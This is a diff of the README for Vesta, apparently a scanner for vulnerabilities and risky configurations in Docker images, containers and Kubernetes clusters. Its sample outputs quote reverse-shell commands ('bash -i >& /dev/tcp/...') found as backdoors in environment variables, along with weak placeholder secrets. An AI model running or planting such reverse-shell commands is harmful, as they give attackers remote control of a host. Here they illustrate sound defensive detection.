@@ -1,3 +1,5 @@
+
+
 <p align="center" style="text-align: center">
     <img src="https://user-images.githubusercontent.com/35037256/212051309-56468d85-4132-4780-9722-d1c0dcc79b1b.png" width="55%">
 <br/>
@@ -6,7 +8,6 @@
 <p align="center">
   A static analysis of vulnerabilities, Docker and Kubernetes cluster configuration detect toolkit based on the real penetration of cloud computing.
 </p>
-
 
 ## Overview
 
@@ -19,6 +20,11 @@ Vesta is a flexible toolkit which can run on physical machines in different type
 ## What can vesta check
 
 > Scan
+- Support scanning input
+  - image
+  - container
+  - filesystem
+  - vm (TODO)
 - Scan the vulnerabilities of major package managements
   - apt/apt-get
   - rpm
@@ -31,51 +37,57 @@ Vesta is a flexible toolkit which can run on physical machines in different type
   - Golang(Go binary)
   - PHP(Composer, major frameworks: laravel, thinkphp, wordpress, wordpress plugins etc)
   - Rust(Rust binary)
+  - Others(Others vulnerable which will cause a potential container escape and check suspicious poison image)
 
 > Docker
 
-| Supported | Check Item                | Description                                                              | Severity                  | Reference                                                                                   |
-|-----------|---------------------------|--------------------------------------------------------------------------|---------------------------|---------------------------------------------------------------------------------------------|
-| ✔         | PrivilegeAllowed          | Privileged module is allowed.                                            | critical                  | [Ref](https://github.com/kvesta/vesta/wiki/Capabilities-and-Privileged-Checking-References) |
-| ✔         | Capabilities              | Dangerous capabilities are opening.                                      | critical                  | [Ref](https://github.com/kvesta/vesta/wiki/Capabilities-and-Privileged-Checking-References) | 
-| ✔         | Volume Mount              | Mount dangerous location.                                                | critical                  | [Ref](https://github.com/kvesta/vesta/wiki/Volume-Mount-Checking-References)                |
-| ✔         | Docker Unauthorized       | 2375 port is opening and unauthorized.                                   | critical                  | [Ref](https://github.com/vulhub/vulhub/blob/master/docker/unauthorized-rce/README.md)       |
-| ✔         | Kernel version            | Kernel version is under the escape version.                              | critical                  | [Ref](https://github.com/kvesta/vesta/wiki/Kernel-Version-References)                       |
-| ✔         | Network Module            | Net Module is `host` and containerd version less than 1.41.              | critical/medium           |                                                                                             |
-| ✔         | Pid Module                | Pid Module is `host`.                                                    | high                      |                                                                                             |
-| ✔         | Docker Server version     | Server version is included the vulnerable version                        | critical/high/ medium/low |                                                                                             |
-| ✔         | Docker env password check | Check weak password in database.                                         | high/medium               |                                                                                             |
-| ✔         | Image tag check           | Image is not tagged or `latest`.                                         | low                       |                                                                                             |
-| ✔         | Docker History            | Docker layers have some  dangerous commands.                             | high/medium               |                                                                                             |
+| Supported | Check Item                | Description                                                            | Severity                  | Reference                                                                                   |
+|-----------|---------------------------|------------------------------------------------------------------------|---------------------------|---------------------------------------------------------------------------------------------|
+| ✔         | PrivilegeAllowed          | Privileged module is allowed.                                          | critical                  | [Ref](https://github.com/kvesta/vesta/wiki/Capabilities-and-Privileged-Checking-References) |
+| ✔         | Capabilities              | Dangerous capabilities are opening.                                    | critical                  | [Ref](https://github.com/kvesta/vesta/wiki/Capabilities-and-Privileged-Checking-References) | 
+| ✔         | Volume Mount              | Mount dangerous location.                                              | critical                  | [Ref](https://github.com/kvesta/vesta/wiki/Volume-Mount-Checking-References)                |
+| ✔         | Docker Unauthorized       | 2375 port is opening and unauthorized.                                 | critical                  | [Ref](https://github.com/vulhub/vulhub/blob/master/docker/unauthorized-rce/README.md)       |
+| ✔         | Kernel version            | Kernel version is under the escape version.                            | critical                  | [Ref](https://github.com/kvesta/vesta/wiki/Kernel-Version-References)                       |
+| ✔         | Network Module            | Net Module is `host` and containerd version less than 1.41.            | critical/medium           |                                                                                             |
+| ✔         | Pid Module                | Pid Module is `host`.                                                  | high                      |                                                                                             |
+| ✔         | Docker Server version     | Server version is included the vulnerable version.                     | critical/high/ medium/low |                                                                                             |
+| ✔         | Docker env password check | Check weak password in database.                                       | high/medium               |                                                                                             |
+| ✔         | Docker History            | Docker layers and environment have some  dangerous commands.           | high/medium               |                                                                                             |
+| ✔         | Docker Backdoor           | Docker env command has malicious commands.                             | critical/high             |                                                                                             |
+| ✔         | Docker Swarm              | Docker swarm has dangerous config or secrets or containers are unsafe. | medium/low                |                                                                                             |
+| ✔         | Docker supply chain       | Docker supply chain has vulnerable configurations                      | critical/high/ medium     | [Ref](https://github.com/kvesta/vesta/wiki/Docker-supply-chain-Checking-References)         |
 
 ---
 
 
 > Kubernetes
 
-| Supported | Check Item                                               | Description                                                                | Severity                  | Reference                                                                                   |
-|-----------|----------------------------------------------------------|----------------------------------------------------------------------------|---------------------------|---------------------------------------------------------------------------------------------|
-| ✔         | PrivilegeAllowed                                         | Privileged module is allowed.                                              | critical                  | [Ref](https://github.com/kvesta/vesta/wiki/Capabilities-and-Privileged-Checking-References) |
-| ✔         | Capabilities                                             | Dangerous capabilities are opening.                                        | critical                  | [Ref](https://github.com/kvesta/vesta/wiki/Capabilities-and-Privileged-Checking-References) |
-| ✔         | PV and PVC                                               | PV is mounted the dangerous location and is active.                        | critical/medium           | [Ref](https://github.com/kvesta/vesta/wiki/Volume-Mount-Checking-References)                |
-| ✔         | RBAC                                                     | RBAC has some unsafe configurations in clusterrolebingding or rolebinding. | high/medium/ low/warning  |                                                                                             |
-| ✔         | Kubernetes-dashborad                                     | Checking `-enable-skip-login` and account permission.                      | critical/high/low         | [Ref](https://blog.heptio.com/on-securing-the-kubernetes-dashboard-16b09b1b7aca)            |
-| ✔         | Kernel version                                           | Kernel version is under the escape version.                                | critical                  | [Ref](https://github.com/kvesta/vesta/wiki/Kernel-Version-References)                       |
-| ✔         | Docker Server version  (k8s versions is less than v1.24) | Server version is included the vulnerable version.                         | critical/high/ medium/low |                                                                                             |
-| ✔         | Kubernetes certification expiration                      | Certification is expired after 30 days.                                    | medium                    |                                                                                             |
-| ✔         | ConfigMap and Secret check                               | Check weak password in ConfigMap or Secret.                                | high/medium               |                                                                                             |
-| ✔         | Auto Mount ServiceAccount Token                          | Mounting default service token.                                            | critical/high/ medium/low | [Ref](https://kubernetes.io/docs/tasks/configure-pod-container/configure-service-account/)  |
-| ✔         | NoResourceLimits                                         | No resource limits are set.                                                | low                       | [Ref](https://www.aquasec.com/cloud-native-academy/docker-container/docker-cis-benchmark/)  |
-| ✔         | Job and Cronjob                                          | No seccomp or seLinux are set in Job or CronJob.                           | low                       | [Ref](https://www.aquasec.com/cloud-native-academy/docker-container/docker-cis-benchmark/)  |
-| ✔         | Envoy admin                                              | Envoy admin is opening and listen to `0.0.0.0`.                            | high/medium               | [Ref](https://www.envoyproxy.io/docs/envoy/latest/start/quick-start/admin#admin)            |
-| ✔         | Cilium version                                           | Cilium has vulnerable version.                                             | critical/high/ medium/low | [Ref](https://security.snyk.io/package/golang/github.com%2Fcilium%2Fcilium)                 |
-| ✔         | Istio configurations                                     | Istio has vulnerable version and vulnerable configurations.                | critical/high/ medium/low |                                                                                             |
-| ✔         | Kubelet 10255 and Kubectl proxy                          | 10255 port is opening or Kubectl proxy is opening.                         | high/medium/low           |                                                                                             |
-| ✔         | Etcd configuration                                       | Etcd safe configuration checking.                                          | high/medium               |                                                                                             |
-| ✔         | Sidecar configurations                                   | Sidecar has some dangerous configurations.                                 | critical/high/ medium/low |                                                                                             |
-| ✔         | Pod annotation                                           | Pod annotation has some unsafe configurations.                             | high/medium/ low/warning  |                                                                                             | 
-| ✔         | DaemonSet                                                | DaemonSet has unsafe configurations.                                       | critical/high/ medium/low |                                                                                             |
-| ✔         | Backdoor                                                 | Backdoor Detection                                                         | critical                  | [Ref](https://github.com/kvesta/vesta/wiki/Backdoor-Detection)                              |
+| Supported | Check Item                                               | Description                                                                | Severity                  | Reference                                                                                           |
+|-----------|----------------------------------------------------------|----------------------------------------------------------------------------|---------------------------|-----------------------------------------------------------------------------------------------------|
+| ✔         | PrivilegeAllowed                                         | Privileged module is allowed.                                              | critical                  | [Ref](https://github.com/kvesta/vesta/wiki/Capabilities-and-Privileged-Checking-References)         |
+| ✔         | Capabilities                                             | Dangerous capabilities are opening.                                        | critical                  | [Ref](https://github.com/kvesta/vesta/wiki/Capabilities-and-Privileged-Checking-References)         |
+| ✔         | PV and PVC                                               | PV is mounted the dangerous location and is active.                        | critical/medium           | [Ref](https://github.com/kvesta/vesta/wiki/Volume-Mount-Checking-References)                        |
+| ✔         | RBAC                                                     | RBAC has some unsafe configurations in clusterrolebingding or rolebinding. | high/medium/ low/warning  |                                                                                                     |
+| ✔         | Kubernetes-dashborad                                     | Checking `-enable-skip-login` and account permission.                      | critical/high/low         | [Ref](https://blog.heptio.com/on-securing-the-kubernetes-dashboard-16b09b1b7aca)                    |
+| ✔         | Kernel version                                           | Kernel version is under the escape version.                                | critical                  | [Ref](https://github.com/kvesta/vesta/wiki/Kernel-Version-References)                               |
+| ✔         | Docker Server version  (k8s versions is less than v1.24) | Server version is included the vulnerable version.                         | critical/high/ medium/low |                                                                                                     |
+| ✔         | Kubernetes certification expiration                      | Certification is expired after 30 days.                                    | medium                    |                                                                                                     |
+| ✔         | ConfigMap and Secret check                               | Check weak password in ConfigMap or Secret.                                | high/medium/low           | [Ref](https://github.com/kvesta/vesta/wiki/ConfigMap-and-Secret-Checking-References)                |
+| ✔         | PodSecurityPolicy check (k8s version under the v1.25)    | PodSecurityPolicy tolerates dangerous pod configurations.                  | high/medium/low           | [Ref](https://kubernetes.io/blog/2021/04/06/podsecuritypolicy-deprecation-past-present-and-future/) |
+| ✔         | Auto Mount ServiceAccount Token                          | Mounting default service token.                                            | critical/high/ medium/low | [Ref](https://kubernetes.io/docs/tasks/configure-pod-container/configure-service-account/)          |
+| ✔         | NoResourceLimits                                         | No resource limits are set.                                                | low                       | [Ref](https://github.com/kvesta/vesta/wiki/Resource-limitation-Checking-References)                 |
+| ✔         | Job and Cronjob                                          | No seccomp or seLinux are set in Job or CronJob.                           | low                       | [Ref](https://www.aquasec.com/cloud-native-academy/docker-container/docker-cis-benchmark/)          |
+| ✔         | Envoy admin                                              | Envoy admin is opening and listen to `0.0.0.0`.                            | high/medium               | [Ref](https://www.envoyproxy.io/docs/envoy/latest/start/quick-start/admin#admin)                    |
+| ✔         | Cilium version                                           | Cilium has vulnerable version.                                             | critical/high/ medium/low | [Ref](https://security.snyk.io/package/golang/github.com%2Fcilium%2Fcilium)                         |
+| ✔         | Istio configurations                                     | Istio has vulnerable version and vulnerable configurations.                | critical/high/ medium/low | [Ref](https://istio.io/latest/news/security/)                                                       |
+| ✔         | Kubelet 10250/10255 and Kubectl proxy                    | 10255/10250 port are opening and unauthorized or Kubectl proxy is opening. | high/medium/low           |                                                                                                     |
+| ✔         | Etcd configuration                                       | Etcd safe configuration checking.                                          | high/medium               |                                                                                                     |
+| ✔         | Sidecar configurations                                   | Sidecar has some dangerous configurations.                                 | critical/high/ medium/low |                                                                                                     |
+| ✔         | Pod annotation                                           | Pod annotation has some unsafe configurations.                             | high/medium/ low/warning  | [Ref](https://github.com/kvesta/vesta/wiki/Annotation-Checking-References)                          | 
+| ✔         | DaemonSet                                                | DaemonSet has unsafe configurations.                                       | critical/high/ medium/low |                                                                                                     |
+| ✔         | Backdoor                                                 | Backdoor Detection.                                                        | critical/high             | [Ref](https://github.com/kvesta/vesta/wiki/Backdoor-Detection)                                      |
+| ✔         | Lateral admin movement                                   | Pod specifics a master node.                                               | medium/low                |                                                                                                     |
+
 
 
 ## Build
@@ -91,15 +103,16 @@ make build
 Example of image or container scan, use `-f` to input by a tar file, start vesta:
 
 ```bash
+# Container
 vesta scan image cve-2019-14234_web:latest
 vesta scan image -f example.tar
-```
 
-or 
-
-```bash
+# Image
 vesta scan container <CONTAINER ID>
 vesta scan container -f example.tar
+
+# Filesystem
+vesta scan fs <path_of_filesystem>
 ```
 
 
@@ -147,6 +160,22 @@ Detected 216 vulnerabilities
 |     |                    |                 |                  |       |          | detected.                                                        |
 +-----+--------------------+-----------------+------------------+-------+----------+------------------------------------------------------------------+
 
+Docker Histories:
++----+---------------+----------------------------+-------+-------+--------+--------------------------------+
+| ID |     NAME      | CURRENT/VULNERABLE VERSION | CVEID | SCORE | LEVEL  |          DESCRIPTION           |
++----+---------------+----------------------------+-------+-------+--------+--------------------------------+
+|  1 | Image History | - / -                      | -     |   0.0 | high   | Confusion value found          |
+|    |               |                            |       |       |        | in ENV: 'command' with         |
+|    |               |                            |       |       |        | the plain text 'bash -i        |
+|    |               |                            |       |       |        | >&/dev/tcp/127.0.0.1/9999 0>&1 |
+|    |               |                            |       |       |        | '.                             |
++----+---------------+----------------------------+-------+-------+--------+--------------------------------+
+|  2 |               | - / -                      | -     |   0.0 | medium | Docker history has found the   |
+|    |               |                            |       |       |        | senstive environment with      |
+|    |               |                            |       |       |        | key 'SECRET_KEY' and value:    |
+|    |               |                            |       |       |        | 123456.                        |
++----+---------------+----------------------------+-------+-------+--------+--------------------------------+
+
 ```
 
 <details>
@@ -162,13 +191,18 @@ Example of docker config scan, start vesta:
 vesta analyze docker
 ```
 
+Or run with dokcer
+```bash
+make run.docker
+```
+
 Output:
 
 ```bash
 2022/11/29 23:06:32 Start analysing
-2022/11/29 23:06:32 Geting engine version
-2022/11/29 23:06:32 Geting docker server version
-2022/11/29 23:06:32 Geting kernel version
+2022/11/29 23:06:32 Getting engine version
+2022/11/29 23:06:32 Getting docker server version
+2022/11/29 23:06:32 Getting kernel version
 
 Detected 3 vulnerabilities
 
@@ -208,8 +242,8 @@ Output:
 
 ```bash
 2022/11/29 23:15:59 Start analysing
-2022/11/29 23:15:59 Geting docker server version
-2022/11/29 23:15:59 Geting kernel version
+2022/11/29 23:15:59 Getting docker server version
+2022/11/29 23:15:59 Getting kernel version
 
 Detected 4 vulnerabilities
 
@@ -224,6 +258,11 @@ Pods:
 |    |                                | sidecar name: vulntest |       | Token:Password123456           | Sidecar EnvFrom       | high     | Sidecar envFrom ConfigMap has  |
 |    |                                | env                            |                                |                       |          | found weak password:           |
 |    |                                |                                |                                |                       |          | 'Password123456'.              |
++    +                                +--------------------------------+--------------------------------+-----------------------+----------+--------------------------------+
+|    |                                | sidecar name: sidecartest |    | MALWARE: bash -i >&            | Sidecar Env           | high     | Container 'sidecartest' finds  |
+|    |                                | env                            | /dev/tcp/10.0.0.1/8080 0>&1    |                       |          | high risk content(score:       |
+|    |                                |                                |                                |                       |          | 0.91 out of 1.0), which is a   |
+|    |                                |                                |                                |                       |          | suspect command backdoor.      |
 +----+--------------------------------+--------------------------------+--------------------------------+-----------------------+----------+--------------------------------+
 |  2 | Name: vulntest2 | Namespace:   | sidecar name: vulntest2 |      | CAP_SYS_ADMIN                  | capabilities.add      | critical | There has a potential          |
 |    | default | Status: Running |    | capabilities                   |                                |                       |          | container escape in privileged |
@@ -312,5 +351,8 @@ Flags:
 
 ```
 
+## Event
 
+### KCon 2023 Weapon list
+- [https://kcon.knownsec.com/index.php?s=bqp&c=category&id=2](https://kcon.knownsec.com/index.php?s=bqp&c=category&id=2)
 
